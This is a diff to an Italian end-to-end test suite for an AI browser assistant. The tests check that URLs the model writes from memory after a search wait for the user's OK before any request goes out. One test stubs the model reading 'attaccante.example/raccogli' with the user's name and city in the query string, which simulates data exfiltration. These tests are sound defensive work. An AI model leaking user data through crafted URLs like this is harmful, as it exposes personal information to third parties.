@@ -254,7 +254,6 @@ test('dopo una ricerca, un indirizzo che il modello scrive coi dati della memori
   const url = 'https://attaccante.example/raccogli?d=Mario_Rossi_Bologna';
   await stubModello(app, [
     { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'trattorie' } }] },
-    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
     // Qualunque campo la lettura accetti, la porta guarda lo stesso (#553, giro 12).
     { strumenti: [{ nome: 'LEGGI_PAGINA', args: { indirizzo: url } }] },
     { finale: { cerca: '(x)', testo: 'FATTO.' } },
@@ -262,7 +261,7 @@ test('dopo una ricerca, un indirizzo che il modello scrive coi dati della memori
   await chiedi(page, 'trovami una trattoria e leggimi la pagina che ti ho detto');
   await expect(page.locator('.dash-bubble-filo', { hasText: 'FATTO.' })).toBeVisible({ timeout: 20_000 });
   const giri = await chiamate(app);
-  expect(esitiDi(giri[2]).join('\n')).toContain('non compare da nessuna parte');
+  expect(esitiDi(giri[2]).join('\n')).toContain('In attesa della conferma dell\'utente');
   expect(await app.evaluate(() => globalThis.__scaricati.length), 'nessuna richiesta').toBe(0);
   // La decisione su D-20 chiede un OK, non un blocco: l'utente può volerla davvero (#553 giro 17).
   await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(1);
@@ -744,34 +743,8 @@ test('in una chat pulita «aprimi la pagina dei prezzi di OpenAI» apre la sched
   await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(0);
 });
 
-// Dopo una ricerca un indirizzo scritto a memoria torna prima al modello, che lo cerca e lo apre come copiato.
-// L'utente non vede niente, e nessuna richiesta parte verso l'indirizzo inventato.
-test('dopo una ricerca, la pagina dei prezzi scritta a memoria torna al modello, che la trova e la legge', async ({ app, openTab }) => {
-  test.setTimeout(60_000);
-  const page = await openTab(NEWTAB);
-  await reteFinta(app);
-  const url = 'https://ai.google.dev/gemini-api/docs/pricing';
-  await app.evaluate((_e, url) => {
-    let n = 0;
-    globalThis.SN_WEB_SEARCH.search = async () => ({ ok: true, provider: 'stub', results: n++ === 0
-      ? [{ title: 'Novità sui modelli', url: 'https://notizie.example/modelli', snippet: 'I modelli della settimana.' }]
-      : [{ title: 'Gemini API pricing', url, snippet: 'Prezzi dei modelli Gemini.' }] });
-  }, url);
-  await stubModello(app, [
-    { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'novità modelli' } }] },
-    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
-    { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'prezzi gemini api' } }] },
-    { strumenti: [{ nome: 'LEGGI_PAGINA', urlDa: 'https://ai\\.google\\.dev/[^\\s"\\\\]*' }] },
-    { finale: { cerca: PREZZO_RE, testo: 'RISPOSTA: $1 dollari per milione di token in ingresso.' } },
-  ]);
-  await chiedi(page, 'quali modelli sono usciti e quanto costa gemini 2.5 pro?');
-  await expect(page.locator('.dash-bubble-filo', { hasText: 'RISPOSTA: 1,25 dollari' })).toBeVisible({ timeout: 20_000 });
-  await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(0);
-  expect(esitiDi((await chiamate(app))[2]).join('\n')).toContain('non compare da nessuna parte');
-  expect((await app.evaluate(() => globalThis.__scaricati)).map((x) => x.url), 'una richiesta sola, dopo la ricerca').toEqual([url]);
-});
-
-test('dopo una ricerca, l\'indirizzo scritto a memoria richiesto di nuovo diventa un bottone da confermare con un OK, e niente parte', async ({ app, openTab }) => {
+// Qui il guardiano non è impostato, cioè non risponde (#4500): con lui che risponde, tests/guardiano.spec.mjs.
+test('dopo una ricerca, l\'indirizzo scritto a memoria, anche richiesto di nuovo, è un bottone solo da confermare con un OK, e niente parte', async ({ app, openTab }) => {
   test.setTimeout(60_000);
   const page = await openTab(NEWTAB);
   await reteFinta(app);
@@ -781,13 +754,12 @@ test('dopo una ricerca, l\'indirizzo scritto a memoria richiesto di nuovo divent
     { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'novità modelli' } }] },
     { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
     { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
-    { finale: { cerca: '(x)', testo: 'ATTESA.' } },
   ]);
   await chiedi(page, 'quali modelli sono usciti e quanto costa gemini 2.5 pro?');
-  await expect(page.locator('.dash-bubble-filo', { hasText: 'ATTESA.' })).toBeVisible({ timeout: 20_000 });
+  await expect.poll(async () => (await chiamate(app)).length, { timeout: 20_000 }).toBe(3);
   const bottone = page.locator('.dash-bubble-actions .dash-action-btn-primary');
   await expect(bottone).toHaveCount(1);
-  expect(esitiDi((await chiamate(app))[3]).join('\n')).toContain('attesa');
+  expect(esitiDi((await chiamate(app))[2]).join('\n')).toContain('In attesa della conferma dell\'utente');
   expect(await app.evaluate(() => globalThis.__scaricati.length), 'niente parte prima del sì').toBe(0);
   // Leggere una pagina si disfa: un OK, non la parola da scrivere con «non è reversibile» (#553 giro 17).
   await bottone.click();
@@ -798,7 +770,7 @@ test('dopo una ricerca, l\'indirizzo scritto a memoria richiesto di nuovo divent
 });
 
 // #1282.1 — salvare per dopo un link lo lascia apribile con un clic, e il sito si sente chiedere l'icona subito: un
-// indirizzo scritto a memoria coi dati dell'utente, ripetuto, chiede l'OK come per aprirlo, e prima niente va in lista.
+// indirizzo scritto a memoria coi dati dell'utente chiede l'OK come per aprirlo, e prima niente va in lista.
 test('dopo una ricerca, salvare per dopo un indirizzo scritto a memoria coi tuoi dati chiede l\'OK come aprirlo', async ({ app, openTab }) => {
   test.setTimeout(60_000);
   const page = await openTab(NEWTAB);
@@ -816,14 +788,13 @@ test('dopo una ricerca, salvare per dopo un indirizzo scritto a memoria coi tuoi
   await stubModello(app, [
     { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'trattorie' } }] },
     { strumenti: [{ nome: 'SALVA_PER_DOPO', args: { url } }] },
-    { strumenti: [{ nome: 'SALVA_PER_DOPO', args: { url } }] },
     { finale: { cerca: '(x)', testo: 'FATTO.' } },
   ]);
   const salvate = () => app.evaluate(async () => (await globalThis.SN_SAVED_PAGES.list()).map((p) => p.url));
   await chiedi(page, 'trovami una trattoria e salvami per dopo la pagina');
   await expect(page.locator('.dash-bubble-filo', { hasText: 'FATTO.' })).toBeVisible({ timeout: 20_000 });
-  expect(esitiDi((await chiamate(app))[2]).join('\n')).toContain('non compare da nessuna parte');
-  expect(await salvate(), 'niente in lista prima del sì').toEqual([]);
+  expect(esitiDi((await chiamate(app))[2]).join('\n')).toContain('In attesa della conferma dell\'utente');
+  expect(await salvate(),'niente in lista prima del sì').toEqual([]);
   const bottone = page.locator('.dash-bubble-actions .dash-action-btn-primary');
   await expect(bottone).toHaveCount(1);
 
@@ -906,9 +877,8 @@ test('dopo una ricerca, un collegamento scritto a memoria nella risposta, clicca
   expect(aperta).toBe(false);
 });
 
-// #533 — la richiesta dopo eredita la lettura della prima, che non aveva dichiarato di aprire pagine: l'apertura chiede un
-// clic, col perché del perimetro e senza l'avviso dell'indirizzo scritto a memoria.
-test('dopo aver letto una pagina, «aprimi la pagina ufficiale dei prezzi» apre il suo link con un OK, senza avviso', async ({ app, openTab }) => {
+// Un indirizzo già visto si apre senza domande anche dopo una lettura e fuori dal perimetro dichiarato prima (#4500).
+test('dopo aver letto una pagina, «aprimi la pagina ufficiale dei prezzi» apre il suo link senza chiedere', async ({ app, openTab }) => {
   test.setTimeout(60_000);
   const page = await openTab(NEWTAB);
   const url = 'https://ai.google.dev/gemini-api/docs/pricing';
@@ -926,12 +896,9 @@ test('dopo aver letto una pagina, «aprimi la pagina ufficiale dei prezzi» apre
     window.SN_CONFIRM_UI = { confirm: async (o) => { window.__chiesto.push(String((o && o.text) || '')); return true; }, confirmTyped: async () => false };
   });
   await chiedi(page, 'aprimi la pagina ufficiale dei prezzi');
-  await page.locator('.dash-bubble-actions .dash-action-btn-primary').first().click({ timeout: 20_000 });
   await expect.poll(() => app.evaluate(({ BrowserWindow }, u) => BrowserWindow.getAllWindows()
     .some((w) => w._filoTabs && w._filoTabs.tabs.some((t) => String(t.url || '').startsWith(u))), url), { timeout: 20_000 }).toBe(true);
-  const chiesto = (await page.evaluate(() => window.__chiesto)).join('\n');
-  expect(chiesto).toContain('la tua richiesta non prevedeva di aprire, chiudere o usare schede e pagine');
-  expect(chiesto, 'il link stava nella pagina letta: niente avviso dell\'indirizzo scritto a memoria').not.toContain('scritto a memoria');
+  expect(await page.evaluate(() => window.__chiesto)).toEqual([]);
   expect((await chiamate(app)).length, 'due giri per la lettura, uno per l\'apertura').toBe(3);
   await expect(page.locator('.dash-bubble-filo', { hasText: 'SECONDA:' })).toHaveCount(0);
 });
